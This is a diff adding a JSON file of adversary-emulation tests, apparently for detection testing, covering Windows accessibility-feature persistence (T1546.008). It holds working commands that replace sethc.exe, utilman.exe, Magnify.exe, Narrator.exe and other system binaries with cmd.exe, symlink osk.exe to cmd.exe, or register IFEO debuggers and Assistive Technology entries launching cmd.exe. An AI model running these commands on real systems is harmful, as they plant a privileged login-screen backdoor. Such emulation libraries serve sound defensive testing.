@@ -1,0 +1,67 @@
+{
+  "ID": "T1546.008",
+  "Title": "Event Triggered Execution: Accessibility Features",
+  "Description": "This technique establishes persistence and privilege escalation by hijacking Windows accessibility feature binaries or their Image File Execution Options debugger settings so that an attacker-controlled program (typically cmd.exe) executes instead of, or alongside, the legitimate accessibility tool.",
+  "atomic_tests": [
+    {
+      "title": "Attaches Command Prompt as a Debugger to a List of Target Processes",
+      "auto_generated_guid": "3309f53e-b22b-4eb6-8fd2-a6cf58b355a9",
+      "description": "Sets a Debugger value under Image File Execution Options for a list of accessibility binaries so cmd.exe is launched whenever they are invoked.",
+      "command": "$input_table = \"#{parent_list}\".split(\",\")\n$Name = \"Debugger\"\n$Value = \"#{attached_process}\"\nForeach ($item in $input_table){\n  $item = $item.trim()\n  $registryPath = \"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\$item\"\n  IF(!(Test-Path $registryPath))\n  {\n    New-Item -Path $registryPath -Force\n    New-ItemProperty -Path $registryPath -Name $name -Value $Value -PropertyType STRING -Force\n  }\n  ELSE\n  {\n    New-ItemProperty -Path $registryPath -Name $name -Value $Value\n  }\n}\n"
+    },
+    {
+      "title": "Replace binary of sticky keys",
+      "auto_generated_guid": "934e90cf-29ca-48b3-863c-411737ad44e3",
+      "description": "Backs up and overwrites the sticky keys binary (sethc.exe) with cmd.exe.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\sethc_backup.exe (copy C:\\Windows\\System32\\sethc.exe C:\\Windows\\System32\\sethc_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\sethc.exe /A\nicacls C:\\Windows\\System32\\sethc.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\sethc.exe\n"
+    },
+    {
+      "title": "Create Symbolic Link From osk.exe to cmd.exe",
+      "auto_generated_guid": "51ef369c-5e87-4f33-88cd-6d61be63edf2",
+      "description": "Deletes osk.exe and creates a symbolic link in its place pointing to cmd.exe to provide an elevated prompt from the login screen.",
+      "command": "IF NOT EXIST %windir%\\System32\\osk.exe.bak (copy %windir%\\System32\\osk.exe %windir%\\System32\\osk.exe.bak) ELSE ( pushd )\ntakeown /F %windir%\\System32\\osk.exe /A\nicacls %windir%\\System32\\osk.exe /grant Administrators:F /t\ndel %windir%\\System32\\osk.exe\nmklink %windir%\\System32\\osk.exe %windir%\\System32\\cmd.exe\n"
+    },
+    {
+      "title": "Atbroker.exe (AT) Executes Arbitrary Command via Registry Key",
+      "auto_generated_guid": "444ff124-4c83-4e28-8df6-6efd3ece6bd4",
+      "description": "Registers a new Assistive Technology entry in the registry pointing to cmd.exe and starts it via atbroker.exe.",
+      "command": " reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /f\n reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f\n reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v StartEXE /t REG_SZ /d C:\\WINDOWS\\system32\\cmd.exe /f\n atbroker /start malware_test\n"
+    },
+    {
+      "title": "Auto-start application on user logon",
+      "auto_generated_guid": "7125eba8-7b30-426b-9147-781d152be6fb",
+      "description": "Registers a new Assistive Technology entry pointing to cmd.exe and sets it as the default Configuration so it runs automatically at user logon.",
+      "command": " reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /f\n reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f\n reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v StartEXE /t REG_SZ /d C:\\WINDOWS\\system32\\cmd.exe /f\n reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\" /v Configuration /t REG_SZ /d malware_test /f\n"
+    },
+    {
+      "title": "Replace utilman.exe (Ease of Access Binary) with cmd.exe",
+      "auto_generated_guid": "1db380da-3422-481d-a3c8-6d5770dba580",
+      "description": "Backs up and overwrites utilman.exe with cmd.exe to allow launching an elevated prompt from the login screen.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\utilman_backup.exe (copy C:\\Windows\\System32\\utilman.exe C:\\Windows\\System32\\utilman_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\utilman.exe /A\nicacls C:\\Windows\\System32\\utilman.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\utilman.exe\n"
+    },
+    {
+      "title": "Replace Magnify.exe (Magnifier binary) with cmd.exe",
+      "auto_generated_guid": "5e4fa70d-c789-470e-85e1-6992b92bb321",
+      "description": "Backs up and overwrites Magnify.exe with cmd.exe to allow launching an elevated prompt from the login screen via the Magnifier toggle.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\Magnify_backup.exe (copy C:\\Windows\\System32\\Magnify.exe C:\\Windows\\System32\\Magnify_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\Magnify.exe /A\nicacls C:\\Windows\\System32\\Magnify.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\Magnify.exe\n"
+    },
+    {
+      "title": "Replace Narrator.exe (Narrator binary) with cmd.exe",
+      "auto_generated_guid": "2002f5ea-cd13-4c82-bf73-e46722e5dc5e",
+      "description": "Backs up and overwrites Narrator.exe with cmd.exe to allow launching an elevated prompt from the login screen via the Narrator toggle.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\Narrator_backup.exe (copy C:\\Windows\\System32\\Narrator.exe C:\\Windows\\System32\\Narrator_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\Narrator.exe /A\nicacls C:\\Windows\\System32\\Narrator.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\Narrator.exe\n"
+    },
+    {
+      "title": "Replace DisplaySwitch.exe (Display Switcher binary) with cmd.exe",
+      "auto_generated_guid": "825ba8ca-71cc-436b-b1dd-ea0d5e109086",
+      "description": "Backs up and overwrites DisplaySwitch.exe with cmd.exe to allow launching an elevated prompt from the login screen via Windows Key + P.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\DisplaySwitch_backup.exe (copy C:\\Windows\\System32\\DisplaySwitch.exe C:\\Windows\\System32\\DisplaySwitch_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\DisplaySwitch.exe /A\nicacls C:\\Windows\\System32\\DisplaySwitch.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\DisplaySwitch.exe\n"
+    },
+    {
+      "title": "Replace AtBroker.exe (App Switcher binary) with cmd.exe",
+      "auto_generated_guid": "210be7ea-d841-40ec-b3e1-ff610bb62744",
+      "description": "Backs up and overwrites AtBroker.exe with cmd.exe to allow launching an elevated prompt from the login screen after toggling an accessibility tool.",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\AtBroker_backup.exe (copy C:\\Windows\\System32\\AtBroker.exe C:\\Windows\\System32\\AtBroker_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\AtBroker.exe /A\nicacls C:\\Windows\\System32\\AtBroker.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\AtBroker.exe\n"
+    }
+  ]
+}
